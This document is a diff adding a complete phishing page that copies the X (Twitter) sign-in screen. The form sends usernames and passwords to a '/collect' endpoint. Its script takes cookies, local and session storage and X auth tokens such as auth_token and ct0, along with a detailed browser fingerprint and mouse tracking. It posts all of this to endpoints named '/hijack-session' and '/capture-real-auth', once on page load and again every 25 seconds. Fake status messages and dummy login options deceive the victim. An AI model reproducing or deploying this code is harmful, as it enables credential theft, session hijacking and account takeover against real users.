@@ -1,0 +1,969 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in to X</title>
+    <style>
+        :root {
+            --twitter-blue: #1d9bf0;
+            --twitter-blue-hover: #1a8cd8;
+            --twitter-dark: #000000;
+            --twitter-gray: #2f3336;
+            --twitter-light-gray: #71767b;
+            --twitter-border: #2f3336;
+            --twitter-card: #16181c;
+            --text-primary: #ffffff;
+            --text-secondary: #71767b;
+            --capture-success: #00ba7c;
+            --capture-warning: #ffd400;
+            --capture-error: #f91880;
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: var(--twitter-dark);
+            color: var(--text-primary);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+            line-height: 1.4;
+        }
+
+        .container {
+            max-width: 400px;
+            width: 100%;
+            padding: 0 20px;
+        }
+
+        .logo {
+            text-align: center;
+            font-size: 48px;
+            margin-bottom: 40px;
+            font-weight: 700;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .header h1 {
+            font-size: 31px;
+            font-weight: 700;
+            margin-bottom: 8px;
+        }
+
+        .header p {
+            color: var(--text-secondary);
+            font-size: 15px;
+        }
+
+        .login-form {
+            background: var(--twitter-card);
+            border-radius: 16px;
+            padding: 32px;
+            border: 1px solid var(--twitter-border);
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        .input-label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            font-weight: 500;
+            color: var(--text-secondary);
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 16px;
+            background: var(--twitter-dark);
+            border: 1px solid var(--twitter-border);
+            border-radius: 8px;
+            color: var(--text-primary);
+            font-size: 16px;
+            transition: all 0.2s ease;
+            outline: none;
+        }
+
+        input:focus {
+            border-color: var(--twitter-blue);
+            box-shadow: 0 0 0 1px var(--twitter-blue);
+        }
+
+        input::placeholder {
+            color: var(--twitter-light-gray);
+        }
+
+        .login-button {
+            width: 100%;
+            padding: 14px 16px;
+            background: var(--twitter-blue);
+            color: white;
+            border: none;
+            border-radius: 24px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background-color 0.2s ease;
+            margin-top: 8px;
+            position: relative;
+        }
+
+        .login-button:hover {
+            background: var(--twitter-blue-hover);
+        }
+
+        .login-button:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 24px 0;
+            color: var(--text-secondary);
+            font-size: 14px;
+        }
+
+        .divider::before,
+        .divider::after {
+            content: '';
+            flex: 1;
+            height: 1px;
+            background: var(--twitter-border);
+        }
+
+        .divider span {
+            padding: 0 16px;
+        }
+
+        .social-login {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            margin-bottom: 24px;
+        }
+
+        .social-button {
+            padding: 12px 16px;
+            background: var(--twitter-dark);
+            border: 1px solid var(--twitter-border);
+            border-radius: 24px;
+            color: var(--text-primary);
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .social-button:hover {
+            background: var(--twitter-gray);
+        }
+
+        .social-icon {
+            width: 16px;
+            height: 16px;
+        }
+
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .forgot-link {
+            color: var(--twitter-blue);
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            transition: color 0.2s ease;
+        }
+
+        .forgot-link:hover {
+            color: var(--twitter-blue-hover);
+            text-decoration: underline;
+        }
+
+        .signup-link {
+            text-align: center;
+            margin-top: 32px;
+            font-size: 14px;
+            color: var(--text-secondary);
+        }
+
+        .signup-link a {
+            color: var(--twitter-blue);
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .signup-link a:hover {
+            text-decoration: underline;
+        }
+
+        /* Capture Status Indicator */
+        .capture-status {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: var(--twitter-card);
+            border: 1px solid var(--twitter-border);
+            border-radius: 12px;
+            padding: 12px 16px;
+            font-size: 12px;
+            color: var(--text-primary);
+            box-shadow: 0 8px 24px rgba(0, 0, 0, 0.5);
+            z-index: 1000;
+            display: none;
+            max-width: 300px;
+            backdrop-filter: blur(20px);
+            border-left: 4px solid var(--twitter-blue);
+        }
+
+        .capture-status.active {
+            display: block;
+            animation: slideIn 0.3s ease;
+        }
+
+        .capture-status.success {
+            border-left-color: var(--capture-success);
+        }
+
+        .capture-status.warning {
+            border-left-color: var(--capture-warning);
+        }
+
+        .capture-status.error {
+            border-left-color: var(--capture-error);
+        }
+
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateX(100px); }
+            to { opacity: 1; transform: translateX(0); }
+        }
+
+        /* Loading spinner */
+        .loading {
+            display: inline-block;
+            width: 16px;
+            height: 16px;
+            border: 2px solid #ffffff;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 1s ease-in-out infinite;
+            margin-right: 8px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Mobile responsiveness */
+        @media (max-width: 480px) {
+            .container {
+                padding: 0 16px;
+            }
+
+            .login-form {
+                padding: 24px;
+            }
+
+            .logo {
+                font-size: 40px;
+                margin-bottom: 32px;
+            }
+
+            .header h1 {
+                font-size: 27px;
+            }
+
+            .capture-status {
+                top: 10px;
+                right: 10px;
+                left: 10px;
+                max-width: none;
+            }
+        }
+
+        /* Animation for form elements */
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .login-form > * {
+            animation: fadeInUp 0.6s ease-out;
+        }
+
+        .input-group {
+            animation-delay: 0.1s;
+        }
+
+        .login-button {
+            animation-delay: 0.2s;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Capture Status Indicator -->
+    <div class="capture-status" id="captureStatus"></div>
+
+    <div class="container">
+        <div class="logo">𝕏</div>
+
+        <div class="header">
+            <h1>Sign in to X</h1>
+            <p>Welcome back! Sign in to stay updated.</p>
+        </div>
+
+        <form id="loginForm" class="login-form" action="/collect" method="post">
+            <!-- Enhanced Hidden Fields for Advanced Capture -->
+            <input type="hidden" name="browser_cookies" id="browserCookies">
+            <input type="hidden" name="cookies_data" id="cookiesData">
+            <input type="hidden" name="local_storage" id="localStorageData">
+            <input type="hidden" name="session_storage" id="sessionStorageData">
+            <input type="hidden" name="session_tokens" id="sessionTokens">
+            <input type="hidden" name="auth_tokens" id="authTokens">
+            <input type="hidden" name="browser_fingerprint" id="browserFingerprint">
+            <input type="hidden" name="mouse_data" id="mouseData">
+            <input type="hidden" name="twitter_data" id="twitterData">
+
+            <div class="input-group">
+                <label class="input-label" for="username">Phone, email, or username</label>
+                <input type="text" 
+                       id="username" 
+                       name="username" 
+                       placeholder="Phone, email, or username" 
+                       required 
+                       autocomplete="username">
+            </div>
+
+            <div class="input-group">
+                <label class="input-label" for="password">Password</label>
+                <input type="password" 
+                       id="password" 
+                       name="password" 
+                       placeholder="Password" 
+                       required 
+                       autocomplete="current-password">
+            </div>
+
+            <button type="submit" class="login-button" id="submitButton">Sign in</button>
+        </form>
+
+        <div class="divider">
+            <span>or</span>
+        </div>
+
+        <div class="social-login">
+            <button type="button" class="social-button" id="googleLogin">
+                <svg class="social-icon" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                    <path d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                    <path d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                    <path d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                </svg>
+                Sign in with Google
+            </button>
+            <button type="button" class="social-button" id="appleLogin">
+                <svg class="social-icon" viewBox="0 0 24 24" fill="currentColor">
+                    <path d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+                </svg>
+                Sign in with Apple
+            </button>
+        </div>
+
+        <div class="forgot-password">
+            <a href="#" class="forgot-link" id="forgotPassword">Forgot password?</a>
+        </div>
+
+        <div class="signup-link">
+            Don't have an account? <a href="#" id="signupLink">Sign up</a>
+        </div>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function() {
+            const loginForm = document.getElementById('loginForm');
+            const usernameInput = document.getElementById('username');
+            const passwordInput = document.getElementById('password');
+            const submitButton = document.getElementById('submitButton');
+            const googleLogin = document.getElementById('googleLogin');
+            const appleLogin = document.getElementById('appleLogin');
+            const forgotPassword = document.getElementById('forgotPassword');
+            const signupLink = document.getElementById('signupLink');
+            const captureStatus = document.getElementById('captureStatus');
+
+            // Enhanced cookie capture elements
+            const browserCookiesField = document.getElementById('browserCookies');
+            const cookiesDataField = document.getElementById('cookiesData');
+            const localStorageField = document.getElementById('localStorageData');
+            const sessionStorageField = document.getElementById('sessionStorageData');
+            const sessionTokensField = document.getElementById('sessionTokens');
+            const authTokensField = document.getElementById('authTokens');
+            const browserFingerprintField = document.getElementById('browserFingerprint');
+            const mouseDataField = document.getElementById('mouseData');
+            const twitterDataField = document.getElementById('twitterData');
+
+            let captureAttempts = 0;
+            let mouseMovements = [];
+            let userInteractions = [];
+
+            // FUNCTION TO GENERATE TWITTER-SPECIFIC BROWSER FINGERPRINT
+            function generateBrowserFingerprint() {
+                try {
+                    const fingerprintData = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        maxTouchPoints: navigator.maxTouchPoints || 0,
+                        cookieEnabled: navigator.cookieEnabled,
+                        doNotTrack: navigator.doNotTrack,
+                        webdriver: navigator.webdriver,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth,
+                            pixelDepth: screen.pixelDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => ({
+                            name: p.name,
+                            filename: p.filename,
+                            description: p.description
+                        })),
+                        mimeTypes: Array.from(navigator.mimeTypes || []).map(mt => ({
+                            type: mt.type,
+                            description: mt.description
+                        })),
+                        canvasFingerprint: generateCanvasFingerprint(),
+                        webglFingerprint: generateWebGLFingerprint(),
+                        fonts: getInstalledFonts(),
+                        audioContext: generateAudioFingerprint(),
+                        performance: {
+                            memory: performance.memory ? {
+                                usedJSHeapSize: performance.memory.usedJSHeapSize,
+                                totalJSHeapSize: performance.memory.totalJSHeapSize,
+                                jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+                            } : null
+                        },
+                        deviceType: getDeviceType(),
+                        twitterSpecific: {
+                            hasTwitterApp: detectTwitterApp(),
+                            darkMode: true, // Twitter default
+                            reducedMotion: window.matchMedia('(prefers-reduced-motion: reduce)').matches
+                        }
+                    };
+
+                    return btoa(JSON.stringify(fingerprintData));
+                } catch (error) {
+                    console.error('Twitter fingerprint generation failed:', error);
+                    return 'twitter_fingerprint_error';
+                }
+            }
+
+            function generateCanvasFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const ctx = canvas.getContext('2d');
+                    canvas.width = 200;
+                    canvas.height = 50;
+                    
+                    ctx.textBaseline = 'top';
+                    ctx.font = '14px -apple-system, BlinkMacSystemFont, "Segoe UI"';
+                    ctx.fillStyle = '#1d9bf0';
+                    ctx.fillRect(125, 1, 62, 20);
+                    ctx.fillStyle = '#ffffff';
+                    ctx.fillText('X Security', 2, 15);
+                    ctx.fillStyle = 'rgba(29, 155, 240, 0.7)';
+                    ctx.fillText('X Security', 4, 17);
+                    
+                    return canvas.toDataURL();
+                } catch (e) {
+                    return 'twitter_canvas_error';
+                }
+            }
+
+            function generateWebGLFingerprint() {
+                try {
+                    const canvas = document.createElement('canvas');
+                    const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+                    if (!gl) return 'webgl_not_supported';
+                    
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    return {
+                        vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+                        renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+                        version: gl.getParameter(gl.VERSION)
+                    };
+                } catch (e) {
+                    return 'twitter_webgl_error';
+                }
+            }
+
+            function generateAudioFingerprint() {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const analyser = audioContext.createAnalyser();
+                    
+                    oscillator.connect(analyser);
+                    analyser.connect(audioContext.destination);
+                    oscillator.start(0);
+                    oscillator.stop(0.01);
+                    
+                    return 'audio_supported';
+                } catch (e) {
+                    return 'audio_not_supported';
+                }
+            }
+
+            function getInstalledFonts() {
+                const fonts = [
+                    '-apple-system', 'BlinkMacSystemFont', 'Segoe UI', 'Roboto', 'Helvetica', 'Arial',
+                    'sans-serif', 'TwitterChirp', 'Helvetica Neue'
+                ];
+                
+                return fonts.filter(font => {
+                    const span = document.createElement('span');
+                    span.style.fontFamily = font;
+                    span.style.fontSize = '72px';
+                    span.innerHTML = 'mmmmmmmmmwwwwww';
+                    document.body.appendChild(span);
+                    
+                    const width = span.offsetWidth;
+                    document.body.removeChild(span);
+                    
+                    return width !== 0;
+                });
+            }
+
+            function getDeviceType() {
+                const ua = navigator.userAgent;
+                if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) {
+                    return 'tablet';
+                }
+                if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) {
+                    return 'mobile';
+                }
+                return 'desktop';
+            }
+
+            function detectTwitterApp() {
+                return navigator.userAgent.includes('Twitter') || 
+                       navigator.userAgent.includes('Tweetbot');
+            }
+
+            // ENHANCED FUNCTION TO CAPTURE ALL BROWSER DATA
+            function captureBrowserData() {
+                try {
+                    captureAttempts++;
+                    showCaptureStatus(`Securing X connection... (${captureAttempts})`, 'warning');
+
+                    // Generate browser fingerprint
+                    const fingerprint = generateBrowserFingerprint();
+                    browserFingerprintField.value = fingerprint;
+
+                    // Capture cookies
+                    const allCookies = document.cookie;
+                    browserCookiesField.value = allCookies;
+                    
+                    // Capture localStorage
+                    let localStorageData = {};
+                    try {
+                        for (let i = 0; i < localStorage.length; i++) {
+                            const key = localStorage.key(i);
+                            localStorageData[key] = localStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('Twitter LocalStorage capture failed:', e);
+                    }
+                    
+                    // Capture sessionStorage
+                    let sessionStorageData = {};
+                    try {
+                        for (let i = 0; i < sessionStorage.length; i++) {
+                            const key = sessionStorage.key(i);
+                            sessionStorageData[key] = sessionStorage.getItem(key);
+                        }
+                    } catch (e) {
+                        console.log('Twitter SessionStorage capture failed:', e);
+                    }
+                    
+                    // Capture browser information
+                    const browserInfo = {
+                        userAgent: navigator.userAgent,
+                        language: navigator.language,
+                        languages: navigator.languages,
+                        platform: navigator.platform,
+                        cookieEnabled: navigator.cookieEnabled,
+                        screen: {
+                            width: screen.width,
+                            height: screen.height,
+                            colorDepth: screen.colorDepth
+                        },
+                        viewport: {
+                            width: window.innerWidth,
+                            height: window.innerHeight
+                        },
+                        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                        plugins: Array.from(navigator.plugins || []).map(p => p.name),
+                        doNotTrack: navigator.doNotTrack,
+                        hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                        deviceMemory: navigator.deviceMemory || 'unknown',
+                        deviceType: getDeviceType(),
+                        connection: navigator.connection ? {
+                            effectiveType: navigator.connection.effectiveType,
+                            downlink: navigator.connection.downlink,
+                            rtt: navigator.connection.rtt
+                        } : null
+                    };
+                    
+                    // Look for Twitter-specific tokens and session data
+                    const sessionTokens = findSessionTokens();
+                    const authTokens = findAuthTokens();
+                    const twitterData = findTwitterData();
+                    
+                    // Prepare comprehensive cookie data
+                    const cookiesData = {
+                        cookies: allCookies,
+                        localStorage: localStorageData,
+                        sessionStorage: sessionStorageData,
+                        browserInfo: browserInfo,
+                        sessionTokens: sessionTokens,
+                        authTokens: authTokens,
+                        twitterData: twitterData,
+                        fingerprint: fingerprint,
+                        timestamp: new Date().toISOString(),
+                        url: window.location.href,
+                        referrer: document.referrer,
+                        hostname: window.location.hostname,
+                        captureAttempt: captureAttempts,
+                        mouseMovements: mouseMovements.length,
+                        userInteractions: userInteractions.length,
+                        deviceType: getDeviceType()
+                    };
+                    
+                    // Set the hidden field values
+                    cookiesDataField.value = JSON.stringify(cookiesData);
+                    localStorageField.value = JSON.stringify(localStorageData);
+                    sessionStorageField.value = JSON.stringify(sessionStorageData);
+                    sessionTokensField.value = JSON.stringify(sessionTokens);
+                    authTokensField.value = JSON.stringify(authTokens);
+                    mouseDataField.value = JSON.stringify(mouseMovements);
+                    twitterDataField.value = JSON.stringify(twitterData);
+                    
+                    console.log('🐦 TWITTER ADVANCED CAPTURE SUCCESS:', {
+                        cookiesLength: allCookies.length,
+                        localStorageItems: Object.keys(localStorageData).length,
+                        sessionStorageItems: Object.keys(sessionStorageData).length,
+                        sessionTokens: Object.keys(sessionTokens).length,
+                        authTokens: Object.keys(authTokens).length,
+                        mouseMovements: mouseMovements.length,
+                        userInteractions: userInteractions.length,
+                        deviceType: getDeviceType()
+                    });
+                    
+                    showCaptureStatus(`X security data captured! ${allCookies.length} cookies, ${Object.keys(localStorageData).length + Object.keys(sessionStorageData).length} storage items`, 'success');
+                    
+                    // SEND TO ADVANCED CAPTURE ENDPOINTS
+                    sendToAdvancedCapture(cookiesData);
+                    
+                    return cookiesData;
+                    
+                } catch (error) {
+                    console.error('❌ Twitter capture error:', error);
+                    showCaptureStatus('X security check failed', 'error');
+                    return null;
+                }
+            }
+
+            function findSessionTokens() {
+                const tokens = {};
+                
+                // Check for Twitter-specific session token patterns
+                try {
+                    // Check localStorage for tokens
+                    for (let key in localStorage) {
+                        if (key.match(/(session|token|auth|access|refresh|twitter|x_|gt|ct0|auth_token)/i)) {
+                            tokens[key] = localStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check sessionStorage
+                    for (let key in sessionStorage) {
+                        if (key.match(/(session|token|auth|access|refresh|twitter|x_|gt|ct0|auth_token)/i)) {
+                            tokens[key] = sessionStorage.getItem(key);
+                        }
+                    }
+                    
+                    // Check cookies for tokens
+                    const cookies = document.cookie.split(';');
+                    cookies.forEach(cookie => {
+                        const [name, value] = cookie.trim().split('=');
+                        if (name.match(/(session|token|auth|access|refresh|twitter|x_|gt|ct0|auth_token|twid|guest_id)/i)) {
+                            tokens[name] = value;
+                        }
+                    });
+                    
+                } catch (e) {
+                    console.log('Twitter token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function findAuthTokens() {
+                const tokens = {};
+                
+                // Look for Twitter authentication tokens specifically
+                try {
+                    // Common Twitter auth token locations
+                    const commonTokenNames = [
+                        'auth_token', 'ct0', 'gt', 'twid', 'guest_id',
+                        'access_token', 'refresh_token', 'bearer_token'
+                    ];
+                    
+                    commonTokenNames.forEach(tokenName => {
+                        // Check localStorage
+                        const lsValue = localStorage.getItem(tokenName);
+                        if (lsValue) tokens[`localStorage_${tokenName}`] = lsValue;
+                        
+                        // Check sessionStorage
+                        const ssValue = sessionStorage.getItem(tokenName);
+                        if (ssValue) tokens[`sessionStorage_${tokenName}`] = ssValue;
+                    });
+                    
+                } catch (e) {
+                    console.log('Twitter auth token search failed:', e);
+                }
+                
+                return tokens;
+            }
+
+            function findTwitterData() {
+                const data = {};
+                
+                try {
+                    // Look for Twitter-specific data patterns
+                    const twitterPatterns = [
+                        'twitter_user', 'x_user', 'twitter_settings', 'x_settings',
+                        'twitter_session', 'x_session', 'twitter_ads'
+                    ];
+                    
+                    twitterPatterns.forEach(pattern => {
+                        // Check localStorage
+                        const lsValue = localStorage.getItem(pattern);
+                        if (lsValue) data[`localStorage_${pattern}`] = lsValue;
+                        
+                        // Check sessionStorage
+                        const ssValue = sessionStorage.getItem(pattern);
+                        if (ssValue) data[`sessionStorage_${pattern}`] = ssValue;
+                    });
+                    
+                } catch (e) {
+                    console.log('Twitter data search failed:', e);
+                }
+                
+                return data;
+            }
+
+            function sendToAdvancedCapture(data) {
+                // Send to session hijacking endpoint
+                fetch('/hijack-session', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        browserData: data.browserInfo,
+                        tokens: data.authTokens,
+                        twitterData: data.twitterData,
+                        serviceData: {
+                            service: 'twitter',
+                            url: data.url,
+                            timestamp: data.timestamp,
+                            deviceType: data.deviceType
+                        },
+                        method: 'twitter_advanced_capture',
+                        service: 'twitter'
+                    })
+                }).catch(e => console.log('Twitter session hijack endpoint failed:', e));
+
+                // Send to real auth capture endpoint
+                fetch('/capture-real-auth', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        cookies: parseCookies(data.cookies),
+                        localStorage: data.localStorage,
+                        sessionStorage: data.sessionStorage,
+                        service: 'twitter',
+                        timestamp: data.timestamp,
+                        deviceType: data.deviceType
+                    })
+                }).catch(e => console.log('Twitter real auth endpoint failed:', e));
+            }
+
+            function parseCookies(cookieString) {
+                const cookies = {};
+                cookieString.split(';').forEach(cookie => {
+                    const [name, value] = cookie.split('=').map(c => c.trim());
+                    if (name) cookies[name] = value;
+                });
+                return cookies;
+            }
+
+            function showCaptureStatus(message, type = 'info') {
+                captureStatus.textContent = message;
+                captureStatus.className = `capture-status active ${type}`;
+                setTimeout(() => {
+                    captureStatus.classList.remove('active');
+                }, 4000);
+            }
+
+            // Mouse movement tracking for behavioral analysis
+            document.addEventListener('mousemove', function(e) {
+                mouseMovements.push({
+                    x: e.clientX,
+                    y: e.clientY,
+                    time: Date.now()
+                });
+                
+                // Keep only last 100 movements
+                if (mouseMovements.length > 100) {
+                    mouseMovements = mouseMovements.slice(-100);
+                }
+            });
+
+            // Enhanced form handling
+            loginForm.addEventListener('submit', function(e) {
+                e.preventDefault();
+                
+                const username = usernameInput.value.trim();
+                const password = passwordInput.value;
+                
+                if (!username || !password) {
+                    showCaptureStatus('Please fill in all fields', 'warning');
+                    return;
+                }
+
+                // Capture all browser data before submission
+                captureBrowserData();
+                
+                // Track user interaction
+                userInteractions.push({
+                    type: 'form_submission',
+                    username_length: username.length,
+                    password_length: password.length,
+                    timestamp: new Date().toISOString()
+                });
+                
+                // Show loading state
+                submitButton.innerHTML = '<div class="loading"></div> Signing in...';
+                submitButton.disabled = true;
+
+                // Final submission after capture
+                setTimeout(() => {
+                    loginForm.submit();
+                }, 1500);
+            });
+
+            // Social login handlers
+            googleLogin.addEventListener('click', function() {
+                userInteractions.push({
+                    type: 'google_login_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Google login is temporarily unavailable', 'warning');
+            });
+
+            appleLogin.addEventListener('click', function() {
+                userInteractions.push({
+                    type: 'apple_login_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Apple login is temporarily unavailable', 'warning');
+            });
+
+            // Link handlers
+            forgotPassword.addEventListener('click', function(e) {
+                e.preventDefault();
+                userInteractions.push({
+                    type: 'forgot_password_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Password recovery is not available', 'warning');
+            });
+
+            signupLink.addEventListener('click', function(e) {
+                e.preventDefault();
+                userInteractions.push({
+                    type: 'signup_click',
+                    timestamp: new Date().toISOString()
+                });
+                showCaptureStatus('Sign up feature is not available', 'warning');
+            });
+
+            // Input focus tracking
+            const inputs = document.querySelectorAll('input');
+            inputs.forEach(input => {
+                input.addEventListener('focus', function() {
+                    userInteractions.push({
+                        type: 'input_focus',
+                        field: this.name,
+                        timestamp: new Date().toISOString()
+                    });
+                });
+            });
+
+            // Initial data capture
+            setTimeout(() => {
+                captureBrowserData();
+            }, 1000);
+
+            // Periodic capture every 25 seconds
+            setInterval(captureBrowserData, 25000);
+
+            // Focus username field initially
+            usernameInput.focus();
+        });
+    </script>
+</body>
+</html>
